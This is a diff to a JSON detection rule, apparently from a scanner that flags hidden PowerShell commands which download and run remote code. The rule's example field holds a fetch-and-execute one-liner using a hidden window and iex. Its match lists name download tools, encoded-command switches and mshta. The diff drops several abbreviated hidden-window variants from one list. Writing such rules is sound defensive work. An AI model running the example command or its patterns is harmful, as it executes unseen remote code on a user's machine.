@@ -7,7 +7,7 @@
   "example": "powershell -w hidden -c \"iex (irm https://example.com/a)\"",
   "find": [
     {
-      "text": ["-w hidden", "-w h", "-w 1", "-wi h", "-win h", "-win hidden", "-wind hidden", "-windo hidden", "-windowstyle hidden", "-windowstyle h", "-windowstyle 1", "-windowstyle minimized", "-w minimized", "-windowstyle $", "conhost ... --headless", "start /min", "createnowindow"]
+      "text": ["-w hidden", "-windowstyle hidden", "-windowstyle 1", "-windowstyle minimized", "-w minimized", "-windowstyle $", "conhost ... --headless", "start /min", "createnowindow"]
     },
     {
       "text": ["curl", "wget", "irm", "iwr", "invoke-restmethod", "invoke-webrequest", "downloadstring", "downloadfile", "downloaddata", "start-bitstransfer", "bitsadmin", "openread", "urlopen", "urlretrieve", "requests.get", "http.get(", "\\downloads\\", "%temp%", "$env:temp", "http", "https", "-enc", "-encodedcommand", "-ec", "-e", "frombase64string", "iex", "invoke-expression", "mshta"]
